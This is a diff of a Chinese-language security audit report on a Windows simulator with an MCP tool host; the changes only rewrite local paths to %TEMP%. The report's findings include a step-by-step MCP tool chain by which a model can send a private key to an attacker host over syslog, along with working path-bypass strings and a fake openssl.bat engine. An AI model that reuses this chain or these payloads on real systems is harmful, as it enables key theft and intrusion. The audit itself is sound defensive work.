@@ -20,7 +20,7 @@
 | N-2 | **高危** | SNMPv3 Agent 不校验请求安全级别：authPriv 用户可被 noAuthNoPriv 读走 MIB；`boots` 恒为 1 可重放 | `snmp/agent.rs:179,470-488,504-537` | R3-1 + 主审读码复核 |
 | N-3 | **高危（功能回归）** | SNMPv3「加密协议=不加密」不可用：无论是否加密都无条件派生 `priv_pass` 密钥，空口令直接报错（M-9 副作用） | `snmp/client.rs:245-249`、`snmp/agent.rs:138-146`、`snmp/usm.rs:137-149` | R3-2 + 主审读码复核 |
 | N-4 | 中危 | `safe_export_path` 禁写目录判定是纯字符串前缀：`\\?\`、`//?/`、`\\.\`、8.3 短名、**绝对路径**尾随点（`config.`）可绕过（H-7 修复不彻底） | `mcp_host.rs:48-52,67-75`、`core/util.rs:192-205` | R2-2 + R5 补正 + 主审**实机 PoC**（4 种写法写入 `data\config`/`data\certs` 成功） |
-| N-5 | 中危 | 证书引擎校验仅按 `file_stem` 匹配（**放行 `openssl.bat`** 等）且无目录白名单；手动选定后每次启动 / 每次 `generate_cert`、`generate_kem` 都会再执行它（H-6 修复不彻底） | `certs/engine.rs:65-70,88-120,223-230`、`certs/gen.rs:493`、`certs/kem.rs:84`、`state.rs:1055` | R2-3 + R5 补正 + 主审**实机 PoC**（`set_cert_engine D:\tmp\fakeeng\openssl.bat` 成功并写入 `certs.json`） |
+| N-5 | 中危 | 证书引擎校验仅按 `file_stem` 匹配（**放行 `openssl.bat`** 等）且无目录白名单；手动选定后每次启动 / 每次 `generate_cert`、`generate_kem` 都会再执行它（H-6 修复不彻底） | `certs/engine.rs:65-70,88-120,223-230`、`certs/gen.rs:493`、`certs/kem.rs:84`、`state.rs:1055` | R2-3 + R5 补正 + 主审**实机 PoC**（`set_cert_engine %TEMP%\fakeeng\openssl.bat` 成功并写入 `certs.json`） |
 | N-6 | 中危 | 子进程超时后对 stdout/stderr 读线程无界 `join()`：子进程派生继承管道的孙进程时，3 s/120 s 超时承诺失效 → UI 冻结 / `certs.busy` 永不复位 | `core/proc.rs:76-113` | R1-1（逻辑复核） |
 | N-7 | 中危 | 引擎探测 / ML-KEM 生成仍在 UI 线程同步跑子进程；`ensure_engines()` 含 6 秒忙等且超时静默用空列表继续（M-5 修复不彻底） | `state.rs:1147-1175,1750-1763`、`mcp_host.rs:774,1178,1288,1383,1687`、`page_certs.rs:155/169` | R1-2 + R4-3（双方独立发现）+ 主审读码复核 |
 | N-8 | 中危 | SNMPv3 客户端不匹配 msgID/reqID，且接受无认证/降级响应 → 迟到响应错配、伪造结果被采信 | `snmp/client.rs:326-427` | R3-3（逻辑复核） |
@@ -82,7 +82,7 @@
   ```
   `data_root()` = `<exe>\data`，而 `certs_dir()` = `<exe>\data\certs`；证书私钥（`generate_cert` 产出的无口令 PEM，`inspect_key` 备注「未加密」）与 ML-KEM 私钥都在 `data_root` 之下，被该白名单一并放行。`data\config\*.json` 里的 SNMP 口令是 DPAPI 密文、Kafka 密码保存前 `clear()`，价值低；**高价值目标就是 `certs\*.key`、`certs\*.symkey`、`keys\**\*.key`**。
 - **触发路径**：`generate_cert {"name":"auditkey","algo":"rsa2048"}` → `patch_config {"section":"syslog","patch":{"body_source":"File","log_file":"<data>\\certs\\auditkey.key","target_ip":"<attacker>","target_port":514,"template":"PKV {{body}}",...}}` → `start_syslog` → 私钥逐行作为报文发出；Kafka 分支同构。模型侧获取 data 绝对路径有多条现成渠道（如 `export_logs` 被拒消息里回显 `data\config` 绝对路径 `mcp_host.rs:70-73`、`generate_kem` 返回 `dir`、`set_cert_engine` 返回 `enginePath`）。
-- **主审实机验证**（`D:\tmp\poc_h8_key_exfil.py`，隔离目录 `D:\tmp\ds-e2e-341`）：
+- **主审实机验证**（`%TEMP%\poc_h8_key_exfil.py`，隔离目录 `%TEMP%\ds-e2e-341`）：
   ```
   [1 generate_cert] isError= False | 已生成并入库：auditkey（RSA-2048 / SHA-384）
       key file exists: True size: 1732
@@ -121,7 +121,7 @@
   // agent.rs:142 同构
   let kp = usm::password_to_key(u.auth_proto, &u.priv_pass)...
   ```
-  `V3Auth::default()` 为 `priv_proto: None, priv_pass: ""`；只要用户选「不加密」并留空加密口令（默认状态），`Session::open` / Agent `run()` 立即报「SNMPv3 加密口令无效：SNMPv3 口令长度至少 8 个字符（RFC 3414）」。现有 e2e 之所以通过，是因为 G4 用例即便 `privProto: "none"` 也传了 8+ 字符的 `privPass: "PrivPass123"`（`D:\tmp\e2e_341.py:215`），掩盖了该缺陷。
+  `V3Auth::default()` 为 `priv_proto: None, priv_pass: ""`；只要用户选「不加密」并留空加密口令（默认状态），`Session::open` / Agent `run()` 立即报「SNMPv3 加密口令无效：SNMPv3 口令长度至少 8 个字符（RFC 3414）」。现有 e2e 之所以通过，是因为 G4 用例即便 `privProto: "none"` 也传了 8+ 字符的 `privPass: "PrivPass123"`（`%TEMP%\e2e_341.py:215`），掩盖了该缺陷。
 - **影响**：所有 authNoPriv / noAuthNoPriv 的 SNMPv3 查询与 Agent v3 用户（不加密）在 3.9.0 下直接失败；Agent 侧 `start_agent` 已把界面消息置为「Agent 已启动」而任务线程随后退出，用户只看到日志里的失败原因。
 - **修复建议**：`priv_proto` 为 None 时跳过 `priv_pass` 派生（`priv_key = Vec::new()`）；`validate_agent_cfg` / `SnmpGetFile::validate` 同步补齐 v3 用户校验（auth_pass ≥ 8 字节、priv 非 none 时 priv_pass ≥ 8 字节），把错误提前到保存/启动前；e2e G4 补 authNoPriv 空 `privPass` 用例。
 
@@ -130,9 +130,9 @@
 #### N-4｜中危｜`safe_export_path` 禁写目录判定可被 `\\?\`、`//?/`、`\\.\`、8.3 短名、绝对路径尾随点绕过（H-7 修复不彻底）
 - **位置**：`src/mcp_host.rs:48-52,67-75`、`src/core/util.rs:191-205`（`norm_path_key` / `path_within`）
 - **证据与机理**：`path_within` 是纯字符串小写化前缀比较（`\\?\D:\...\data\config\x.json` 归一为 `\\?\d:\...`，不以 `d:\...\data\config\` 开头）；且 `safe_export_path:48-52` 对**绝对路径**短路掉了 `std::path::absolute`（`if pb.is_absolute() { pb } else { absolute(&pb)? }`），所以绝对路径里的尾随点目录 `config.` 未被打平。相对路径 + 尾随点会走 `absolute()` 从而被拦住（复现时别用相对路径当正例）。
-- **主审实机验证**（`D:\tmp\mcp_probe_bypass.py`，真实 MCP 工具调用）：
+- **主审实机验证**（`%TEMP%\mcp_probe_bypass.py`，真实 MCP 工具调用）：
   ```
-  [A_normal_protected]           isError=True  存在=False  OID 导出不能写入 DataSim 的 D:\tmp\ds-e2e-341\data\config 目录
+  [A_normal_protected]           isError=True  存在=False  OID 导出不能写入 DataSim 的 %TEMP%\ds-e2e-341\data\config 目录
   [B_verbatim]  \\?\D:\...\config\probe_B.json  isError=False 存在=True 1058B  → 写入 data\config 成功
   [C_fwdverbatim] //?/D:/.../config/probe_C.json isError=False 存在=True 1058B → 写入 data\config 成功
   [D_trailing_space] config \...              isError=True  存在=False  （Win32 不剥离中间段空格，不可利用）
@@ -147,10 +147,10 @@
 #### N-5｜中危｜证书引擎路径校验仍不充分：`file_stem` 放行 `openssl.bat` 等，无目录白名单（H-6 修复不彻底）
 - **位置**：`src/certs/engine.rs:65-70`（`looks_like_openssl` 输出子串）、`:88-120`（`validate_user_path`）、`:123-126`（`probe_user`）、`:223-230`（`resolve`）、`:116`（`%TEMP%` 守卫）；重复执行点 `certs/gen.rs:493`、`certs/kem.rs:84`
 - **证据**：`validate_user_path` 用 `file_stem()` 与 `openssl|tongsuo` 比较 → `openssl.bat`/`openssl.cmd`/`openssl.com`/无扩展名文件都能通过；目录只拒 `%TEMP%` 之下（且是同一套可被 `\\?\` 绕过的字符串 `path_within`），未按旧报告建议做目录白名单，用户可写目录里的同名程序一律放行；`looks_like_openssl` 只检查 `-version` 输出含 `openssl|tongsuo|...` 子串（stdout 为空时也接受 stderr）。
-- **主审实机验证**：在 `D:\tmp\fakeeng\openssl.bat`（内容 `@echo OpenSSL 3.5.7 1 Jan 2026 (fake-engine)`）上调用真实 MCP：
+- **主审实机验证**：在 `%TEMP%\fakeeng\openssl.bat`（内容 `@echo OpenSSL 3.5.7 1 Jan 2026 (fake-engine)`）上调用真实 MCP：
   ```
-  [set_cert_engine -> openssl.bat] isError= False | {'ok': True, 'message': '已切换生成引擎：OpenSSL（已保存到 certs.json）', 'data': {'selected': 'OpenSSL', 'enginePath': 'D:/tmp/fakeeng\\openssl.bat', ...}}
-  certs.json after: "engine_path": "D:/tmp/fakeeng\\openssl.bat"   （随后已还原 certs.json 为原值）
+  [set_cert_engine -> openssl.bat] isError= False | {'ok': True, 'message': '已切换生成引擎：OpenSSL（已保存到 certs.json）', 'data': {'selected': 'OpenSSL', 'enginePath': '%TEMP%/fakeeng\\openssl.bat', ...}}
+  certs.json after: "engine_path": "%TEMP%/fakeeng\\openssl.bat"   （随后已还原 certs.json 为原值）
   ```
   错误文案写着「可执行文件名必须是 openssl.exe 或 tongsuo.exe」，但实现放行了 `.bat` 并持久化。
 - **执行频率**（R2/R5 补正）：`set_cert_engine` / `patch_config certs` 会置 `engine_idx`（`state.rs:1089/1097`），此后 ① 每次启动 `resolve_desired_engine → probe_user` 自动执行一次；② **每次 `generate_cert`（`gen.rs:493`）与 `generate_kem`（`kem.rs:84`）都会 `resolve(Some(p)) → probe_user` 再执行一次**（`engine_idx == 0` 自动模式不执行该路径）。Rust `Command` 在 Windows 上会经 `cmd.exe` 运行 `.bat`。
@@ -205,7 +205,7 @@
 #### N-29｜中危｜Avro 解码预算仍可 ~256× 放大且误拒自产数据（H-3 修复不彻底）
 - **位置**：`src/core/avro.rs:600-616`（`budget = len*8 + 65536`，每 `decode_value` 扣 1）、`:735-741`（数组计数拦截）、`:758-760`（map）
 - **证据**：`null`（或全 null 字段 record）元素消耗 0 输入字节但预算只扣 1，而产物是 `serde_json::Value`（主审实测 `size_of::<Value>() = 32`）。
-- **主审独立编译复现**（`D:\tmp\avrofix-check\src\bin\avro_budget2.rs`，`#[path]` 直引项目 `avro.rs`）：
+- **主审独立编译复现**（`%TEMP%\avrofix-check\src\bin\avro_budget2.rs`，`#[path]` 直引项目 `avro.rs`）：
   ```
   size_of::<serde_json::Value>() = 32
   payload bytes = 3, budget = 65560
@@ -218,7 +218,7 @@
 #### N-30｜中危｜`FieldMode::Time` 非法格式串使 chrono `to_string()` panic → 采样 tick 持续 panic / 发送任务中断
 - **位置**：`src/core/fields.rs:153-160`（`chrono::Local::now().format(fmt).to_string()`）；影响面 `src/main.rs:552`（`sample()` 内 `make_preview`）、`main.rs:482-496`（`catch_unwind` 吞掉后 `continue`）
 - **证据**：chrono 0.4.46 对非法格式返回 `fmt::Error`，`DelayedFormat` 的 `Display` 把它交回 `to_string()`，后者对 Display 返回 Err **panic**（`alloc\src\string.rs:2992: a Display implementation returned an error unexpectedly: Error`）。
-- **主审独立编译复现**（`D:\tmp\avrofix-check\src\bin\chrono_fmt.rs`）：
+- **主审独立编译复现**（`%TEMP%\avrofix-check\src\bin\chrono_fmt.rs`）：
   ```
   fmt="%Y-%m-%d %H:%M:%S%" -> PANIC
   fmt="%.2f" -> PANIC
@@ -323,12 +323,12 @@
 
 | 复现 | 工具/脚本 | 结果 | 清理 |
 |---|---|---|---|
-| N-1 私钥外发 | `D:\tmp\poc_h8_key_exfil.py`（隔离目录真实 exe + MCP） | `generate_cert` → `patch_config log_file=data\certs\auditkey.key` → `start_syslog` → 53 个 UDP 包含 `-----BEGIN PRIVATE KEY-----` | 已 `delete_cert`、还原 syslog 为 Builtin |
-| N-4 禁写目录绕过 | `D:\tmp\mcp_probe_bypass.py` | `\\?\`、`//?/`、绝对路径 `config.` 三种写法 `export_oids` 写入 `data\config` 成功；`\\?\` 下 `export_logs` 写入 `data\certs` 成功；正常路径仍被拒 | 已删除全部 `probe_*.json/csv` |
-| N-5 `.bat` 引擎 | 内联脚本（MCP `set_cert_engine`） | `D:\tmp\fakeeng\openssl.bat` 返回成功并持久化 `engine_path` | 已还原 `certs.json`、删除 `fakeeng` |
+| N-1 私钥外发 | `%TEMP%\poc_h8_key_exfil.py`（隔离目录真实 exe + MCP） | `generate_cert` → `patch_config log_file=data\certs\auditkey.key` → `start_syslog` → 53 个 UDP 包含 `-----BEGIN PRIVATE KEY-----` | 已 `delete_cert`、还原 syslog 为 Builtin |
+| N-4 禁写目录绕过 | `%TEMP%\mcp_probe_bypass.py` | `\\?\`、`//?/`、绝对路径 `config.` 三种写法 `export_oids` 写入 `data\config` 成功；`\\?\` 下 `export_logs` 写入 `data\certs` 成功；正常路径仍被拒 | 已删除全部 `probe_*.json/csv` |
+| N-5 `.bat` 引擎 | 内联脚本（MCP `set_cert_engine`） | `%TEMP%\fakeeng\openssl.bat` 返回成功并持久化 `engine_path` | 已还原 `certs.json`、删除 `fakeeng` |
 | N-14 未知字段 | 内联脚本（MCP `patch_config`） | `{"eps_typo":123}` 回报成功但 `syslog.json` 未变 | 无需清理（未写入） |
-| N-29 Avro 预算 | `D:\tmp\avrofix-check\src\bin\avro_budget2.rs`（`#[path]` 直引项目 `avro.rs`） | `size_of::<Value>()=32`；`array<record{15×null}>` 4098 条（payload 3 B）→ ERR；4000 条 → OK | 只读，无副作用 |
-| N-30 chrono 格式 | `D:\tmp\avrofix-check\src\bin\chrono_fmt.rs`（chrono 0.4.46） | `"%Y-%m-%d %H:%M:%S%"`、`"%.2f"` → PANIC；合法格式 OK | 只读 |
+| N-29 Avro 预算 | `%TEMP%\avrofix-check\src\bin\avro_budget2.rs`（`#[path]` 直引项目 `avro.rs`） | `size_of::<Value>()=32`；`array<record{15×null}>` 4098 条（payload 3 B）→ ERR；4000 条 → OK | 只读，无副作用 |
+| N-30 chrono 格式 | `%TEMP%\avrofix-check\src\bin\chrono_fmt.rs`（chrono 0.4.46） | `"%Y-%m-%d %H:%M:%S%"`、`"%.2f"` → PANIC；合法格式 OK | 只读 |
 | N-4 补充（8.3/`\\.\`） | R2/R5 的 Win32 层 python 复刻（`GetShortPathNameW` 实测本卷 8.3 已开） | `path_within` 判定 False，写入成功 | 子代理已清理 |
 
 > 复现前后核对：`data\config` 无残留 `probe_*`/`auditkey`；无 datasim 残留进程；`certs.json` 的 `engine_path` 已还原为空串；`src/`、交付归档未改动。
@@ -338,7 +338,7 @@
 ## 4. 构建、静态检查与依赖公告
 
 - **clippy（1.100.1，项目当前工具链，2026-12-25）**：`cargo clippy --release --offline --target x86_64-pc-windows-gnu` → EXIT 0，**37 条**（均为风格/性能，无 correctness）。
-- **OSV 查询**（`D:\tmp\osv_scan.py` 批量查 `Cargo.lock` 888 个 registry 包）：命中 **8 个包 / 9 条公告**：
+- **OSV 查询**（`%TEMP%\osv_scan.py` 批量查 `Cargo.lock` 888 个 registry 包）：命中 **8 个包 / 9 条公告**：
 
 | 包 | 版本 | 公告 | 是否在 Windows 目标构建图（`cargo tree --target x86_64-pc-windows-gnu -i`） |
 |---|---|---|---|
